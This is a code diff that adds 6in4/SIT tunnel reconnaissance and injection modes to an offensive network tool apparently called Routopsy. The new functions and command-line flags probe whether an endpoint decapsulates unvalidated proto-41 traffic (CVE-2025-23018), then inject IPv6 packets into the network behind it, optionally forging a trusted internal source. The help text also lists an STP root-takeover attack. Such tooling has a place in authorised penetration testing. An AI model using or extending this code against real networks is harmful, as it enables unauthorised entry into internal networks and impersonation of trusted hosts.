@@ -318,6 +318,124 @@ def run_ipip_inject(interface, target, inner_target, inner_src, spoof_src, count
               'target network to confirm delivery.')
 
 
+def run_sit_scan(interface, target, overlay, inner_target, inner_src, timeout):
+    """Self-contained 6in4/SIT recon: prove an endpoint decapsulates unvalidated 6in4.
+
+    Per CVE-2025-23018 (the IPv6-inner member of CERT/CC VU#199397), many endpoints
+    decapsulate any proto-41 packet addressed to them and route the inner IPv6
+    packet onward, without checking the outer source is their configured peer. We
+    send a 6in4-wrapped ICMPv6 echo whose inner source is our own (reachable) IPv6
+    address and watch for the echo reply to return un-encapsulated. Same primitive
+    as --ipip-scan, with an IPv6 inner packet and ICMPv6.
+    """
+    from routopsy.protocols import sit
+
+    # Build the inner-target list: explicit --sit-inner-target, else sweep the
+    # likely hosts of --sit-overlay, else there is nothing sensible to probe.
+    if inner_target:
+        inner_targets = [inner_target]
+    elif overlay:
+        inner_targets = sit.inner_probe_targets(overlay)
+    else:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]6in4 scan needs an inner IPv6 target: supply --sit-inner-target '
+              'or --sit-overlay (the IPv6 subnet behind the endpoint).')
+        sys.exit(1)
+
+    src = sit._default_inner_src(interface, inner_src)
+    if not src:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]No IPv6 source address on {}. Give --sit-inner-src an IPv6 that '
+              'routes back to you (6in4 needs an IPv6 return path).'.format(interface))
+        sys.exit(1)
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]6in4 recon against {} via {} - inner probes to {} (reply-to {})'.format(
+              target, interface, ','.join(inner_targets), src))
+
+    def _progress(inner_dst, hit):
+        if hit:
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]{} decapsulated our 6in4 - {} replied'.format(
+                      target, hit['responder']))
+
+    hits = sit.scan(target, inner_targets, interface, inner_src=src,
+                    timeout=timeout, progress=_progress)
+
+    if not hits:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No decapsulated reply. The endpoint may validate its tunnel '
+              'source (not vulnerable), filter the probe, or there is no IPv6 '
+              'return path to {}.'.format(src))
+        return
+
+    print(Fore.GREEN + Style.BRIGHT +
+          '\n[+]{} decapsulates unvalidated 6in4 (CVE-2025-23018):'.format(target))
+    for h in hits:
+        print(Fore.GREEN + Style.BRIGHT +
+              '    inner target {} -> {} answered'.format(
+                  h['inner_target'], h['responder']))
+    print(Fore.GREEN + Style.BRIGHT +
+          '    => you can inject inner IPv6 packets into the network behind {}.'.format(target))
+
+
+def run_sit_inject(interface, target, inner_target, inner_src, spoof_src, count, listen):
+    """Self-contained 6in4/SIT injection: push an inner IPv6 packet into the far network.
+
+    Once --sit-scan confirms an endpoint decapsulates unvalidated 6in4, this wraps
+    an ICMPv6 echo in an outer IPv4 header (proto 41) and sends it to the endpoint,
+    which routes the inner IPv6 packet inward. The inner source is yours to set:
+    your own (reachable) IPv6 round-trips as a live foothold; a trusted internal
+    IPv6 spoofs that host onto the far segment one-way.
+    """
+    from routopsy.protocols import sit
+
+    if not inner_target:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]--sit-inject needs --sit-inner-target (the inner IPv6 destination).')
+        sys.exit(1)
+
+    src = spoof_src or sit._default_inner_src(interface, inner_src)
+    if not src:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]No IPv6 source address on {}. Give --sit-inner-src or '
+              '--sit-spoof-src an IPv6 inner source.'.format(interface))
+        sys.exit(1)
+    spoofed = bool(spoof_src)
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]6in4 injection to {} via {} - inner {} -> {}{}'.format(
+              target, interface, src, inner_target,
+              ' (SPOOFED source)' if spoofed else ''))
+    if spoofed and listen:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Spoofed source is one-way; replies route to {}, not to you. '
+              '--sit-listen will likely capture nothing.'.format(src))
+
+    def _progress(i, total):
+        print(Fore.YELLOW + Style.BRIGHT + '[-]  sent {}/{}'.format(i, total))
+
+    result = sit.inject(target, src, inner_target, interface,
+                        count=count, listen=listen, progress=_progress)
+
+    print(Fore.GREEN + Style.BRIGHT +
+          '[+]Injected {} 6in4-encapsulated packet(s) toward {}.'.format(
+              result['sent'], inner_target))
+    if listen:
+        if result['replies']:
+            responders = sorted({r['responder'] for r in result['replies']})
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]Live foothold: {} replied ({} reply/replies) -> {} '
+                  'decapsulates and routes your traffic inward.'.format(
+                      ', '.join(responders), len(result['replies']), target))
+        else:
+            print(Fore.YELLOW + Style.BRIGHT +
+                  '[-]No replies captured. The inner target may be silent, the '
+                  'source unreachable (spoofed/one-way), or the endpoint filtered.')
+    else:
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]One-way injection complete (no --sit-listen). Capture inside the '
+              'target network to confirm delivery.')
+
+
 def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
                    count, listen):
     """Self-contained GRE injection: push an inner packet into the far network.
@@ -1293,6 +1411,14 @@ def cli():
     parser.add_argument('--ipip-local-ip', required=False, metavar='CIDR', help='Inner/overlay address to assign to the kernel IP-in-IP tunnel for --ipip-connect, e.g. 10.0.0.66/30 (optional).')
     parser.add_argument('--ipip-route', required=False, metavar='CIDR[,CIDR...]', help='Internal destination(s) to route through the --ipip-connect tunnel (e.g. an internal BGP peer /32). Comma-separated.')
     parser.add_argument('--ipip-disconnect', required=False, action='store_true', help='Tear down the kernel IP-in-IP tunnel created by --ipip-connect.')
+    parser.add_argument('--sit-scan', required=False, metavar='ENDPOINT_IP', help='6in4/SIT recon (self-contained): test whether a 6in4 tunnel endpoint decapsulates unvalidated proto-41 and routes the inner IPv6 packet inward (CVE-2025-23018). Sends a 6in4-wrapped ICMPv6 echo whose inner IPv6 source is ours and watches for the reply to return un-encapsulated. The IPv6-inner sibling of --ipip-scan. Needs --interface and an IPv6 return path. Pair with --sit-inner-target or --sit-overlay.')
+    parser.add_argument('--sit-overlay', required=False, metavar='CIDR', help='IPv6 network expected behind the 6in4 endpoint (e.g. 2001:db8:20::/64); Routopsy probes its first host (::1) as the inner target for --sit-scan.')
+    parser.add_argument('--sit-inner-target', required=False, metavar='IP6', help='A single internal IPv6 to probe as the inner destination for --sit-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --sit-overlay.')
+    parser.add_argument('--sit-inner-src', required=False, metavar='IP6', help='IPv6 source for the inner probe (must route back to you); defaults to a global IPv6 on --interface. The decapsulated reply returns here.')
+    parser.add_argument('--sit-inject', required=False, metavar='ENDPOINT_IP', help='6in4/SIT injection (self-contained): once --sit-scan confirms the endpoint decapsulates unvalidated 6in4, wrap an ICMPv6 echo in an outer IPv4 header (proto 41) and inject it into the IPv6 network behind it. Needs --interface and --sit-inner-target. Set --sit-spoof-src to forge a trusted internal IPv6 source (one-way); pair with --sit-listen to confirm a round-trip foothold.')
+    parser.add_argument('--sit-spoof-src', required=False, metavar='IP6', help='Forge this inner IPv6 source for --sit-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to a global IPv6 on --interface (round-trips).')
+    parser.add_argument('--sit-count', required=False, type=int, default=3, metavar='N', help='Number of inner packets to inject for --sit-inject (default 3).')
+    parser.add_argument('--sit-listen', required=False, type=float, default=0.0, metavar='SECONDS', help='For --sit-inject: capture replies to the inner IPv6 source for this many seconds (confirms a live foothold when the source is your own/reachable address).')
     parser.add_argument('--lldp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for LLDP (802.1AB) announcements on --interface and report each neighbour\'s identity, model, port, management address and VLAN membership. LLDP is announce-only (~30s interval), so pair with --scan-timeout (default 35s listen).')
     parser.add_argument('--stp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for STP/RSTP BPDUs on --interface and report the current root bridge, every transmitting bridge, and whether we could win the root election. Pair with --scan-timeout (default 10s).')
     parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
@@ -1416,6 +1542,28 @@ def cli():
                 sys.exit(1)
         run_ipip_connect(args.interface, args.ipip_connect, args.ipip_local_ip,
                          args.ipip_route, args.ipip_disconnect)
+        sys.exit(0)
+
+    # --sit-scan is a self-contained recon mode: probe a 6in4 endpoint and report
+    # whether it decapsulates unvalidated proto-41 inward (CVE-2025-23018).
+    if args.sit_scan:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --sit-scan.')
+            sys.exit(1)
+        run_sit_scan(args.interface, args.sit_scan, args.sit_overlay,
+                     args.sit_inner_target, args.sit_inner_src,
+                     float(args.scan_timeout) if args.scan_timeout else 2.0)
+        sys.exit(0)
+
+    # --sit-inject is the 6in4 companion: inject an inner IPv6 packet into the
+    # network behind a 6in4 endpoint. Handle and exit.
+    if args.sit_inject:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --sit-inject.')
+            sys.exit(1)
+        run_sit_inject(args.interface, args.sit_inject, args.sit_inner_target,
+                       args.sit_inner_src, args.sit_spoof_src,
+                       args.sit_count, args.sit_listen)
         sys.exit(0)
 
     # --vxlan-inject is the Phase 2 companion: a self-contained overlay
